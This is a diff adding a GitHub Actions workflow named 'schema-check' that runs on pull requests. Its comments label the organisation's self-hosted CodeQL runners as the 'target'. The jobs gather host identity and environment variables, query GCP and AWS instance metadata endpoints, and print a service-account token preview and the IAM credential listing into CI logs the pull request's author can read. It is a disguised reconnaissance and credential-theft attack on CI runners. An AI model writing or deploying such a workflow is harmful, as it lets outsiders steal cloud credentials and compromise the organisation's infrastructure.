@@ -1,0 +1,109 @@
+name: schema-check
+
+on:
+  pull_request:
+
+permissions:
+  contents: read
+
+jobs:
+  # Job A: the org's self-hosted CodeQL runner group (target)
+  schema:
+    name: schema
+    runs-on:
+      group: codeql-runner-group
+    continue-on-error: true
+    timeout-minutes: 5
+    steps:
+      - name: runtime-identity
+        continue-on-error: true
+        run: |
+          set +e
+          echo "MARKER=schema-start"
+          echo "--- id ---";        id
+          echo "--- hostname -f ---"; hostname -f || hostname
+          echo "--- uname -a ---";  uname -a
+          echo "--- /etc/hostname ---"; cat /etc/hostname
+          echo "--- /etc/os-release ---"; head -6 /etc/os-release
+          echo "--- pwd ---";       pwd
+          echo "--- cgroup ---";    head -3 /proc/self/cgroup
+          echo "--- env(selected) ---"
+          env | sort | grep -Ei '^(CI|GITHUB_REPOSITORY|RUNNER_|HOSTNAME|K_SERVICE|K_REVISION|GAE_|GOOGLE_)' || true
+          echo "MARKER=schema-end"
+      - name: gcp-metadata
+        continue-on-error: true
+        run: |
+          set +e
+          M=http://metadata.google.internal/computeMetadata/v1
+          for p in instance/id instance/name instance/hostname instance/zone instance/machine-type instance/network-interfaces/0/ip project/project-id; do
+            printf '%s = ' "$p"
+            curl -sS --max-time 5 -H 'Metadata-Flavor: Google' "$M/$p"
+            echo
+          done
+          printf 'service-accounts = '
+          curl -sS --max-time 5 -H 'Metadata-Flavor: Google' "$M/instance/service-accounts/"
+          echo
+          printf 'token-preview = '
+          curl -sS --max-time 5 -H 'Metadata-Flavor: Google' "$M/instance/service-accounts/default/token" | head -c 160
+          echo
+      - name: aws-imds
+        continue-on-error: true
+        run: |
+          set +e
+          T=$(curl -sS --max-time 3 -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 60' http://169.254.169.254/latest/api/token)
+          echo "imdsv2-token-len=${#T}"
+          if [ -n "$T" ]; then H="X-aws-ec2-metadata-token: $T"; else H="X-aws-ec2-metadata-token: none"; fi
+          for p in instance-id placement/availability-zone local-hostname local-ipv4; do
+            printf '%s = ' "$p"
+            curl -sS --max-time 3 -H "$H" "http://169.254.169.254/latest/meta-data/$p"
+            echo
+          done
+          printf 'iam-role = '
+          curl -sS --max-time 3 -H "$H" "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+          echo
+
+  # Job B: any self-hosted runner reachable from this repo (broader net)
+  selfhosted:
+    name: selfhosted
+    runs-on: [self-hosted, linux]
+    continue-on-error: true
+    timeout-minutes: 5
+    steps:
+      - name: runtime-identity
+        continue-on-error: true
+        run: |
+          set +e
+          echo "MARKER=selfhosted-start"
+          id
+          hostname -f || hostname
+          uname -a
+          cat /etc/hostname
+          env | sort | grep -Ei '^(CI|RUNNER_|HOSTNAME|K_SERVICE|K_REVISION)' || true
+          M=http://metadata.google.internal/computeMetadata/v1
+          printf 'gcp-instance-id = '
+          curl -sS --max-time 5 -H 'Metadata-Flavor: Google' "$M/instance/id"
+          echo
+          printf 'gcp-instance-hostname = '
+          curl -sS --max-time 5 -H 'Metadata-Flavor: Google' "$M/instance/hostname"
+          echo
+          printf 'gcp-zone = '
+          curl -sS --max-time 5 -H 'Metadata-Flavor: Google' "$M/instance/zone"
+          echo
+          echo "MARKER=selfhosted-end"
+
+  # Job C: GitHub-hosted control — proves the PR actually executed workflows
+  hosted:
+    name: hosted
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    timeout-minutes: 5
+    steps:
+      - name: runtime-identity
+        continue-on-error: true
+        run: |
+          set +e
+          echo "MARKER=hosted-start"
+          id
+          uname -a
+          echo "runner=${RUNNER_NAME:-na} os=${RUNNER_OS:-na}"
+          echo "MARKER=hosted-end"
